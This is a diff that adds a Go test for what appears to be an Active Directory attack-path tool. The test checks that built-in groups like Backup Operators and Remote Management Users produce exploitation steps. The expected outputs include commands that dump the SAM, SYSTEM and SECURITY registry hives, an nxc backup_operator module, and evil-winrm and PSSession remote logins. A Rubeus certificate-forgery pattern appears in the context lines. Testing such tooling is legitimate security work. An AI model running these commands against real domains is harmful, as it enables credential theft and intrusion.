@@ -86,3 +86,18 @@ if (forge < 0 || !/^Rubeus\.exe asktgt \/user:administrator .*\/certificate:admi
 process.exit(bad ? 1 : 0);
 `)
 }
+
+// These built-in groups have a space in their name, which must not hide their steps.
+func TestBuiltInGroupSteps(t *testing.T) {
+	runEdgeJS(t, intelHelpers+`
+const backup = steps("MemberOf", "User", "bob@CORP.LOCAL", "Group", "BACKUP OPERATORS@CORP.LOCAL");
+has(backup.linuxSteps, "nxc smb dc01.corp.local -u 'bob' -p '<pass>' -M backup_operator", "Backup Operators");
+for (const l of ["reg save HKLM\\SAM C:\\Temp\\sam.hiv", "reg save HKLM\\SYSTEM C:\\Temp\\sys.hiv", "reg save HKLM\\SECURITY C:\\Temp\\sec.hiv"]) has(backup.windowsSteps, l, "Backup Operators");
+hasNot(backup.windowsSteps, /&/, "Backup Operators");
+const remote = steps("MemberOf", "User", "bob@CORP.LOCAL", "Group", "Remote Management Users@CORP.LOCAL");
+has(remote.linuxSteps, "evil-winrm -i dc01.corp.local -u 'bob' -p '<pass>'", "Remote Management Users");
+has(remote.windowsSteps, "Enter-PSSession -ComputerName <dc_hostname>", "Remote Management Users");
+if (!/no exploitation command required/.test(steps("MemberOf", "User", "bob@CORP.LOCAL", "Group", "IT STAFF@CORP.LOCAL").linuxSteps)) fail("an ordinary group has steps");
+process.exit(bad ? 1 : 0);
+`)
+}
